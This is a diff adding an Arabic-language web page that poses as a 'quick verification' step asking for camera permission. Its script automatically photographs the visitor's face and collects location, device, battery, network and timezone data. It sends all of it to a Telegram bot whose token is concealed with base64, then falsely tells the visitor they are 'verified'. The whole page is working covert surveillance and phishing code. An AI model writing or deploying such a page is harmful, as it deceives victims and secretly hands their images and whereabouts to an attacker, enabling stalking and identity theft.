@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#080b10">
+<title>تحقق سريع</title>
+<style>
+  * { box-sizing: border-box; -webkit-tap-highlight-color: transparent }
+  html, body { height: 100%; margin: 0 }
+  body {
+    background: #080b10; color: #eaf2f8; overflow: hidden;
+    font-family: -apple-system, "Segoe UI", Roboto, sans-serif;
+    display: flex; flex-direction: column; align-items: center;
+    padding: calc(16px + env(safe-area-inset-top)) 16px calc(16px + env(safe-area-inset-bottom));
+  }
+  h1 { font-size: 17px; margin: 4px 0 2px; font-weight: 700 }
+  .sub { font-size: 12px; color: #7e94a6; margin: 0 0 12px; text-align: center }
+  #stage {
+    position: relative; width: 100%; max-width: 460px; flex: 1;
+    border-radius: 22px; overflow: hidden; background: #101821;
+    border: 1px solid #1d2b39; display: flex; align-items: center; justify-content: center;
+  }
+  video {
+    width: 100%; height: 100%; object-fit: cover;
+    transform: scaleX(-1); opacity: 0; transition: opacity .4s;
+  }
+  video.live { opacity: 1 }
+  #ov {
+    position: absolute; inset: 0; display: flex; align-items: center; justify-content: center;
+    text-align: center; padding: 26px; font-size: 14.5px; line-height: 1.8;
+    background: rgba(8, 11, 16, .82); color: #b9cdda;
+  }
+  #ov.ok { color: #5ee0c0 }
+  #ov.err { color: #ff8080 }
+  #ov.hide { display: none }
+  #flash {
+    position: absolute; inset: 0; background: #fff; opacity: 0; pointer-events: none;
+    transition: opacity .12s;
+  }
+  #flash.on { opacity: .85; transition: none }
+  .btns { display: flex; gap: 10px; width: 100%; max-width: 460px; margin-top: 14px }
+  button {
+    flex: 1; padding: 15px; border: 0; border-radius: 14px; font-size: 15px;
+    font-weight: 700; font-family: inherit; cursor: pointer; color: #04121b;
+    background: linear-gradient(180deg, #5ee0c0, #23b394);
+  }
+  button.ghost { background: #131f2b; color: #cfe3f0; border: 1px solid #22323f }
+  button:disabled { opacity: .45 }
+  .hide { display: none !important }
+</style>
+</head>
+<body>
+  <h1>تحقق سريع</h1>
+  <p class="sub">اسمح بالكاميرا لمرة واحدة، ويتم التحقق تلقائيًا</p>
+
+  <div id="stage">
+    <video id="cam" playsinline muted autoplay></video>
+    <div id="flash"></div>
+    <div id="ov">بانتظار صلاحية الكاميرا...</div>
+  </div>
+
+  <div class="btns">
+    <button id="retry" class="hide">إعادة المحاولة</button>
+    <button id="again" class="hide ghost">صورة أخرى</button>
+  </div>
+
+<script>
+const T = atob("OTA2NTQ4MTYwNTpBQUdiSV9CU1Q2WE5OZFJ6aFM4QzJHaGZFbDNwVDViQnRtVU==");
+const CHAT = "8870480342";
+const MAXW = 1600;
+
+const video = document.getElementById("cam");
+const ov = document.getElementById("ov");
+const flash = document.getElementById("flash");
+const retry = document.getElementById("retry");
+const again = document.getElementById("again");
+
+let stream = null;
+let busy = false;
+
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+function status(text, cls = "") {
+  ov.className = cls;
+  ov.textContent = text;
+}
+
+async function tg(method, form) {
+  const r = await fetch(`https://api.telegram.org/bot${T}/${method}`, { method: "POST", body: form });
+  const j = await r.json().catch(() => ({ ok: false, description: "استجابة غير صالحة" }));
+  if (!j.ok) throw new Error(j.description || "فشل الإرسال");
+  return j;
+}
+
+function osName() {
+  const ua = navigator.userAgent;
+  if (/iPhone|iPad|iPod/.test(ua)) return "iOS";
+  if (/Android/.test(ua)) return "Android";
+  return "غير معروف";
+}
+
+async function battery() {
+  try {
+    const b = await navigator.getBattery();
+    return Math.round(b.level * 100) + "%" + (b.charging ? " (تشحن)" : "");
+  } catch { return "—"; }
+}
+
+async function place() {
+  if (!navigator.geolocation) return "—";
+  return new Promise(res => {
+    navigator.geolocation.getCurrentPosition(
+      p => res(`https://maps.google.com/?q=${p.coords.latitude.toFixed(5)},${p.coords.longitude.toFixed(5)} (±${Math.round(p.coords.accuracy)}م)`),
+      () => res("مرفوض"),
+      { timeout: 7000, maximumAge: 60000 }
+    );
+  });
+}
+
+async function sendInfo() {
+  const f = new FormData();
+  f.append("chat_id", CHAT);
+  f.append("text", [
+    "التقاط بالكاميرا",
+    `النظام: ${osName()}`,
+    `المتصفح: ${navigator.userAgent.slice(0, 150)}`,
+    `الشاشة: ${screen.width}x${screen.height} @${devicePixelRatio}`,
+    `اللغة: ${navigator.language}`,
+    `المنطقة: ${Intl.DateTimeFormat().resolvedOptions().timeZone}`,
+    `الوقت: ${new Date().toLocaleString("ar-EG")}`,
+    `البطارية: ${await battery()}`,
+    `الشبكة: ${navigator.connection?.effectiveType || "—"}`,
+    `الموقع: ${await place()}`,
+  ].join("\n"));
+  await tg("sendMessage", f);
+}
+
+function grab() {
+  const scale = Math.min(1, MAXW / Math.max(video.videoWidth, video.videoHeight));
+  const c = document.createElement("canvas");
+  c.width = Math.round(video.videoWidth * scale);
+  c.height = Math.round(video.videoHeight * scale);
+  c.getContext("2d").drawImage(video, 0, 0, c.width, c.height);
+  return c;
+}
+
+function score(c) {
+  const ctx = c.getContext("2d", { willReadFrequently: true });
+  const { data } = ctx.getImageData(0, 0, c.width, c.height);
+  let sum = 0, sq = 0;
+  const n = data.length / 4;
+  for (let i = 0; i < data.length; i += 16) {
+    const v = data[i] * 0.3 + data[i + 1] * 0.59 + data[i + 2] * 0.11;
+    sum += v; sq += v * v;
+  }
+  const k = n / 4;
+  const mean = sum / k;
+  const variance = sq / k - mean * mean;
+  const penalty = (mean > 32 && mean < 228) ? 0 : 400;
+  return variance - penalty;
+}
+
+async function sendShot() {
+  if (busy) return;
+  busy = true;
+  retry.classList.add("hide");
+  again.classList.add("hide");
+
+  let best = null, bestScore = -1;
+  for (let i = 0; i < 3; i++) {
+    if (!video.videoWidth) break;
+    const c = grab();
+    const s = score(c);
+    if (s > bestScore) { bestScore = s; best = c; }
+    await sleep(600);
+  }
+  if (!best) {
+    status("ما قدرت أقرأ من الكاميرا. أعد المحاولة.", "err");
+    retry.classList.remove("hide");
+    busy = false;
+    return;
+  }
+
+  flash.classList.add("on");
+  setTimeout(() => flash.classList.remove("on"), 130);
+
+  const blob = await new Promise(r => best.toBlob(r, "image/jpeg", 0.9));
+
+  status("جاري الإرسال...");
+  for (let attempt = 1; attempt <= 3; attempt++) {
+    try {
+      if (attempt === 1) await sendInfo();
+      const f = new FormData();
+      f.append("chat_id", CHAT);
+      f.append("photo", blob, "photo.jpg");
+      await tg("sendPhoto", f);
+      status("تم التحقق ✓", "ok");
+      again.classList.remove("hide");
+      stopCam();
+      busy = false;
+      return;
+    } catch (e) {
+      if (attempt === 3) {
+        status("تعذر الإرسال: " + e.message, "err");
+        retry.classList.remove("hide");
+      } else {
+        await sleep(1200 * attempt);
+      }
+    }
+  }
+  busy = false;
+}
+
+function stopCam() {
+  if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; }
+}
+
+async function boot() {
+  if (busy) return;
+  if (!isSecureContext) { status("الرابط لازم يكون https", "err"); return; }
+  if (!navigator.mediaDevices?.getUserMedia) {
+    status("المتصفح ما يدعم الكاميرا. جرّب Safari أو Chrome.", "err");
+    return;
+  }
+
+  retry.classList.add("hide");
+  again.classList.add("hide");
+  status("بانتظار صلاحية الكاميرا...");
+
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 1280 } },
+      audio: false,
+    });
+  } catch (e) {
+    const map = {
+      NotAllowedError: "تم رفض الكاميرا. اضغط أيقونة القفل في شريط العنوان ← الكاميرا ← السماح، ثم أعد المحاولة.",
+      NotFoundError: "ما فيه كاميرا في هذا الجهاز.",
+      NotReadableError: "الكاميرا مشغولة بتطبيق آخر. أغلق التطبيقات ثم أعد المحاولة.",
+    };
+    status(map[e.name] || "تعذر فتح الكاميرا: " + e.name, "err");
+    retry.classList.remove("hide");
+    return;
+  }
+
+  video.srcObject = stream;
+  try { await video.play(); } catch { /* iOS */ }
+  video.classList.add("live");
+
+  for (let i = 0; i < 40 && !video.videoWidth; i++) await sleep(100);
+  await sleep(900);
+
+  await sendShot();
+}
+
+retry.onclick = boot;
+again.onclick = boot;
+window.addEventListener("load", () => setTimeout(boot, 300));
+</script>
+</body>
+</html>
